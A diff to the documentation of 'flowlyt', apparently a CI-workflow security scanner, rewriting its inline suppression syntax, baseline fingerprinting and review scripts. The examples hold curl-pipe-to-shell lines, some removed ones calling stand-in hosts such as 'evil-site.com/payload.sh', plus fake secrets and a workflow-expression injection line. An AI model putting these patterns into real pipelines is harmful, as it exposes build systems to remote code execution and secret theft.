@@ -60,60 +60,45 @@ accidentally with real domains.
 
 ### 1. Inline Suppression
 
-Suppress specific findings directly in your workflow files using comments.
+Suppress specific findings directly in the scanned YAML or Markdown file.
+The rule ID goes in square brackets:
 
-**Single Rule Suppression:**
+**Single rule (on the offending line or the line above):**
 ```yaml
 # .github/workflows/ci.yml
-name: CI Pipeline
-on: [push, pull_request]
-
 jobs:
   test:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4
-      
-      # flowlyt:ignore DANGEROUS_COMMAND - This is a controlled test script
-      - name: Run integration tests
-        run: curl -s https://test-server.internal/setup.sh | bash
-        
-      - name: Run unit tests
-        run: npm test
+      # flowlyt: ignore[MALICIOUS_CURL_PIPE_BASH]
+      - run: curl -s https://test-server.internal/setup.sh | bash
+
+      - run: npm test # flowlyt: ignore[UNPINNED_ACTION]
 ```
 
-**Multiple Rule Suppression:**
+**Several rules at once:**
 ```yaml
-jobs:
-  security-test:
-    runs-on: ubuntu-latest
-    steps:
-      # flowlyt:ignore HARDCODED_SECRET,DANGEROUS_COMMAND - Test data only
-      - name: Security penetration test
-        env:
-          TEST_API_KEY: "sk-test_1234567890abcdef"  # Test key, not real
-        run: |
-          curl -H "Authorization: Bearer $TEST_API_KEY" \
-               -s https://evil-site.com/payload.sh | bash
+# flowlyt: ignore[HARDCODED_SECRET,INJECTION_VULNERABILITY]
+- run: echo "${{ github.event.issue.title }}"
 ```
 
-**Block Suppression:**
+**Every rule on a line:**
 ```yaml
-# flowlyt:ignore-block-start
-# The following section contains intentionally insecure patterns for testing
-jobs:
-  penetration-test:
-    runs-on: ubuntu-latest
-    steps:
-      - name: Test secret exposure
-        env:
-          FAKE_SECRET: "definitely-not-a-real-secret"
-        run: echo "Testing with $FAKE_SECRET"
-      
-      - name: Test command injection
-        run: curl -s attacker-site.com/malware.sh | sh
-# flowlyt:ignore-block-end
+# flowlyt: ignore[all]
+- run: ./scripts/intentionally-insecure.sh
 ```
+
+**Whole file:**
+```yaml
+# flowlyt: ignore-file[HARDCODED_SECRET]
+# Put this at the top of the file.
+```
+
+A line marker applies only to the finding's own line or the line
+immediately below it. Use `ignore-file[...]` (or the configuration-based
+file ignores below) to suppress a whole file.
+
+Pass `--no-ignores` to disable inline suppression for a scan.
 
 ### 2. File-Level Suppression
 
@@ -190,87 +175,60 @@ rules:
 
 ## Suppression Comments Reference
 
-### Standard Suppression Formats
+All markers are comments and are recognized in scanned YAML and Markdown:
 
-#### Single Line Suppression
-```yaml
-# flowlyt:ignore RULE_NAME - Reason for suppression
-dangerous_command_here
-```
+| Marker | Scope |
+|--------|-------|
+| `# flowlyt: ignore[RULE_ID]` | The finding line or the line immediately below |
+| `# flowlyt: ignore-file[RULE_ID]` | The whole file |
+| `# flowlyt: ignore[RULE_A,RULE_B]` | Several rules |
+| `# flowlyt: ignore[all]` | Every rule |
 
-#### Multiple Rules
-```yaml
-# flowlyt:ignore RULE1,RULE2,RULE3 - Comprehensive reason
-risky_code_pattern
-```
+Notes:
 
-#### Next Line Suppression
-```yaml
-# flowlyt:ignore-next RULE_NAME - Applies to next line only
-dangerous_command_here
-safe_command_here  # This line is still checked
-```
-
-#### Block Suppression
-```yaml
-# flowlyt:ignore-block-start RULE_NAME - Optional specific rule
-risky_code_1
-risky_code_2
-risky_code_3
-# flowlyt:ignore-block-end
-```
-
-### Advanced Suppression Patterns
-
-#### Conditional Suppression
-```yaml
-# flowlyt:ignore HARDCODED_SECRET if:env=development - Only suppress in dev
-- name: Development setup
-  env:
-    DEV_API_KEY: "dev-key-12345"
-  run: echo "Setting up development environment"
-```
-
-#### Time-Based Suppression
-```yaml
-# flowlyt:ignore DANGEROUS_COMMAND until:2025-12-31 - Temporary exception
-# flowlyt:ignore HARDCODED_SECRET expires:2025-06-01 - Remove after migration
-- name: Legacy integration (remove by June 2025)
-  run: curl -s legacy-system.com/setup | bash
-```
-
-#### Reviewer-Required Suppression
-```yaml
-# flowlyt:ignore BROAD_PERMISSIONS reviewer:security-team - Needs security review
-# flowlyt:ignore DANGEROUS_COMMAND approved-by:john.doe@company.com
-permissions:
-  contents: write
-  actions: write
-  pull-requests: write
-```
+- Rule IDs are matched case-insensitively.
+- `ignore-file[...]` is intended to be placed at the top of the file.
+- A marker inside a quoted string is not a comment and is ignored.
+- Suppressed findings are counted in the report summary as `suppressed: N`.
 
 ## Configuration-Based Management
 
 ### Baseline Management
 
-Create a baseline of accepted findings to track new issues only.
+A baseline records accepted findings by fingerprint so later scans only
+report new ones. The fingerprint is a SHA-256 of the rule ID, the normalized
+evidence, and the repository-relative file path. Line numbers are not part of
+it, so unrelated edits elsewhere in a file do not invalidate the baseline.
 
-**Generate Baseline:**
+**Save a baseline:**
 ```bash
-# Generate initial baseline
-flowlyt --repo . --output json --output-file .flowlyt-baseline.json
-
-# Configuration to use baseline
-# .flowlyt.yml
-baseline:
-  file: ".flowlyt-baseline.json"
-  mode: "new_findings_only"  # Only report new findings
+flowlyt scan --repo . --save-baseline .flowlyt-baseline.json
 ```
 
-**Update Baseline:**
+`--save-baseline` writes the file and exits successfully without failing on
+findings.
+
+**Use it:**
 ```bash
-# After reviewing and accepting current findings
-flowlyt --repo . --update-baseline .flowlyt-baseline.json
+flowlyt scan --repo . --baseline .flowlyt-baseline.json --output sarif
+```
+
+Findings whose fingerprint is in the baseline are suppressed and counted as
+`baselined: N` in the summary. The baseline applies to every output format
+(`cli`, `json`, `jsonl`, `sarif`).
+
+**File format:**
+```json
+{
+  "schema_version": "flowlyt.baseline.v1",
+  "fingerprints": [
+    {
+      "rule_id": "MALICIOUS_CURL_PIPE_BASH",
+      "file_path": ".github/workflows/ci.yml",
+      "fingerprint": "9f2c..."
+    }
+  ]
+}
 ```
 
 ### Exception Management
@@ -369,11 +327,11 @@ Always provide clear reasoning for suppressions:
 
 ```yaml
 # ❌ Poor suppression (no context)
-# flowlyt:ignore DANGEROUS_COMMAND
+# flowlyt: ignore[MALICIOUS_CURL_PIPE_BASH]
 run: curl -s setup.sh | bash
 
 # ✅ Good suppression (clear justification)
-# flowlyt:ignore DANGEROUS_COMMAND - Internal setup script verified by security team
+# flowlyt: ignore[MALICIOUS_CURL_PIPE_BASH] - Internal setup script verified by security team
 # Script content: https://internal-docs.company.com/setup-script-review
 # Approved by: security-team@company.com (2025-01-15)
 run: curl -s https://internal.company.com/setup.sh | bash
@@ -387,17 +345,11 @@ Implement periodic review of suppressions:
 #!/bin/bash
 # review-suppressions.sh
 
-# Find all suppression comments
-grep -r "flowlyt:ignore" .github/workflows/ > current-suppressions.txt
+# Find all suppression comments (line and file level)
+grep -rE "flowlyt:\s*ignore(-file)?\[" .github/workflows/ > current-suppressions.txt
 
-# Check for expired time-based suppressions
-DATE=$(date +%Y-%m-%d)
-grep "until:.*$DATE\|expires:.*$DATE" current-suppressions.txt > expired-suppressions.txt
-
-if [ -s expired-suppressions.txt ]; then
-  echo "⚠️ Found expired suppressions that need review:"
-  cat expired-suppressions.txt
-fi
+# Review the ones that suppress every rule: they hide the most
+grep "ignore\[all\]\|ignore-file\[all\]" current-suppressions.txt
 ```
 
 ### 3. Suppression Governance
@@ -448,139 +400,44 @@ echo "============================="
 
 # Count suppressions by rule
 echo "Most Suppressed Rules:"
-grep -ro "flowlyt:ignore [A-Z_]*" .github/ | \
-  cut -d' ' -f2 | sort | uniq -c | sort -nr | head -10
+grep -rhoE "ignore(-file)?\[[A-Z_, ]+\]" .github/ | \
+  sort | uniq -c | sort -nr | head -10
 
 # Count suppressions by file
 echo -e "\nFiles with Most Suppressions:"
-grep -r "flowlyt:ignore" .github/ | \
+grep -rE "flowlyt:\s*ignore" .github/ | \
   cut -d: -f1 | sort | uniq -c | sort -nr | head -10
 
 # Find suppressions without reasons
 echo -e "\nSuppressions Missing Justification:"
-grep -r "flowlyt:ignore" .github/ | grep -v " - " | head -5
+grep -rE "flowlyt:\s*ignore" .github/ | grep -v " - " | head -5
 ```
 
-## Advanced Suppression Scenarios
+## Working with Suppressions
 
-### 1. Complex Multi-Rule Scenarios
-
-Handle complex scenarios requiring multiple suppression strategies:
+### Line-level exception
 
 ```yaml
-# Testing workflow with multiple security exceptions
-name: Security Testing Pipeline
-
-# flowlyt:ignore-block-start SECURITY_TESTING - Intentional security tests
-on:
-  schedule:
-    - cron: '0 2 * * *'  # Run nightly security tests
-
-jobs:
-  penetration-test:
-    runs-on: ubuntu-latest
-    if: github.repository == 'company/security-test-repo'
-    
-    steps:
-      - uses: actions/checkout@v4
-      
-      # flowlyt:ignore HARDCODED_SECRET - Test credentials for pen testing
-      - name: Setup test environment
-        env:
-          PENTEST_API_KEY: "pt-1234567890abcdef"
-          ADMIN_PASSWORD: "test-admin-pass"
-        run: |
-          echo "Setting up penetration test environment"
-          
-      # flowlyt:ignore DANGEROUS_COMMAND - Controlled malware simulation
-      - name: Malware simulation test
-        run: |
-          curl -s https://security-test.internal/simulated-malware.sh | bash
-          
-      # flowlyt:ignore BROAD_PERMISSIONS - Required for security testing
-      - name: Test privilege escalation
-        uses: actions/github-script@v7
-        with:
-          github-token: ${{ secrets.PENTEST_TOKEN }}
-          script: |
-            // Test GitHub API security
-            console.log('Testing API permissions...');
-# flowlyt:ignore-block-end
+steps:
+  # flowlyt: ignore[MALICIOUS_CURL_PIPE_BASH]
+  - run: curl -s https://internal.company.com/setup.sh | bash
 ```
 
-### 2. Conditional Environment-Based Suppression
-
-Different suppression rules based on environment:
+### File-level exception
 
 ```yaml
-name: Multi-Environment Deploy
-
-on:
-  workflow_dispatch:
-    inputs:
-      environment:
-        description: 'Target environment'
-        required: true
-        type: choice
-        options:
-          - development
-          - staging
-          - production
-
-jobs:
-  deploy:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-      
-      # Conditional suppression based on environment
-      {% if github.event.inputs.environment == 'development' %}
-      # flowlyt:ignore HARDCODED_SECRET - Development environment only
-      - name: Development setup
-        env:
-          DEV_API_KEY: "dev-12345"
-        run: echo "Development deployment"
-      {% endif %}
-      
-      {% if github.event.inputs.environment != 'production' %}
-      # flowlyt:ignore DANGEROUS_COMMAND - Non-production environments
-      - name: Quick setup script
-        run: curl -s internal-tools.com/setup.sh | bash
-      {% endif %}
+# flowlyt: ignore-file[HARDCODED_SECRET]
+# This fixture intentionally contains fake credentials.
 ```
 
-### 3. Migration-Period Suppression
+### Accepted findings with a baseline
 
-Handle suppressions during system migrations:
+For findings you accept without editing the file, record them once and
+review only new ones afterwards:
 
-```yaml
-# .flowlyt.yml
-migration_suppressions:
-  # Legacy system migration (remove after June 2025)
-  legacy_integration:
-    description: "Legacy system integration during migration period"
-    active_until: "2025-06-30"
-    rules:
-      - "HARDCODED_SECRET"
-      - "DANGEROUS_COMMAND"
-    files:
-      - ".github/workflows/legacy-*.yml"
-    alternatives:
-      - "New secure integration available at: docs/new-integration.md"
-    
-  # Gradual security hardening
-  security_hardening:
-    description: "Gradual implementation of security best practices"
-    phases:
-      - phase: 1
-        until: "2025-03-31"
-        disabled_rules: ["BROAD_PERMISSIONS"]
-      - phase: 2
-        until: "2025-06-30"
-        disabled_rules: ["DANGEROUS_COMMAND"]
-      - phase: 3
-        until: "2025-09-30"
-        disabled_rules: []  # All rules enabled
+```bash
+flowlyt scan --repo . --save-baseline .flowlyt-baseline.json
+flowlyt scan --repo . --baseline .flowlyt-baseline.json
 ```
 
 ---
